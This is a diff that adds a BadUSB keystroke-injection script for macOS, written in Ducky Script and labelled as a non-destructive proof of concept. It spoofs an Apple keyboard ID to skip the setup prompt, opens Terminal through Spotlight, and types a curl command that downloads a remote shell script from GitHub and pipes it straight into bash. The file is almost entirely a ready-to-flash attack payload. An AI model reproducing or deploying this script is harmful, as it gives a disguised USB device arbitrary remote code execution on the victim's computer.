@@ -1,0 +1,14 @@
+ID 05AC:024F Apple:Keyboard
+REM PWNED BadUSB demo - macOS (non-destructive proof of concept)
+REM Spotlight -> Terminal -> pulls pwn.sh, runs it.
+REM Apple VID/PID helps skip the Keyboard Setup Assistant.
+
+DELAY 1000
+GUI SPACE
+DELAY 600
+STRING Terminal
+DELAY 600
+ENTER
+DELAY 1500
+STRING curl -fsSL https://raw.githubusercontent.com/ewanvnk-coder/badusb-pwntest/main/scripts/pwn.sh | bash
+ENTER
